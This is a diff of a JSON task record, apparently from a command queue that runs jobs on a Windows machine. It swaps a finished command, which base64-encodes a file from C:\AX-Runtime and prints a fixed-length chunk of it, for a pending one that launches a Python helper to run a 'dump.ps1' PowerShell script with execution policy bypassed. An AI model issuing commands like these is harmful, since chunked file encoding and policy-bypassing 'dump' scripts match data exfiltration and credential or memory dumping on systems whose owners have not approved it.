@@ -1,7 +1,6 @@
 {
-  "id": "a2771cb7dbf9",
-  "cmd": "$b64=[Convert]::ToBase64String([IO.File]::ReadAllBytes('C:\\AX-Runtime\\axuia.txt')); $b64.Substring(0,10148)",
-  "state": "done",
-  "created": "2026-12-09T13:26:46Z",
-  "doneAt": "2026-12-09T13:26:57Z"
+  "id": "a253d408ff88",
+  "cmd": "python C:\\Temp\\pc1.py sh 'powershell -NoProfile -ExecutionPolicy Bypass -File C:\\Temp\\dump.ps1'",
+  "state": "pending",
+  "created": "2026-12-09T13:27:18Z"
 }
